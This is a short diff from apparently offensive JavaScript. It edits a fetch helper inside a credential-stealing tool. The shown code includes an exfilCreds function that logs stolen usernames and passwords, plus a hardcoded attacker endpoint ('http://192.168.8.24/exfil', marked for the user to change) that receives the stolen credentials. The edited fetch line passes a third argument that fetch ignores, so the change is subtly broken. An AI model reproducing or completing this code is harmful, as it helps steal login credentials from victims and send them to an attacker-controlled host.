@@ -165,7 +165,7 @@ async function exfilCreds() {
   displayLogMsg('EXFILTRATING CREDS: ' + stolenUsername + ':' + stolenPassword);
 }
 async function getUri(inputUri) {
-  return await fetch(inputUri, {mode: 'no-cors'});
+  return await fetch(inputUri, { cache: 'no-store' }, { mode: 'no-cors' });
 }
 // HARDCODED VALUES
 const attVpsExfilCreds = 'http://192.168.8.24/exfil';   // !!! CHANGE THIS !!!
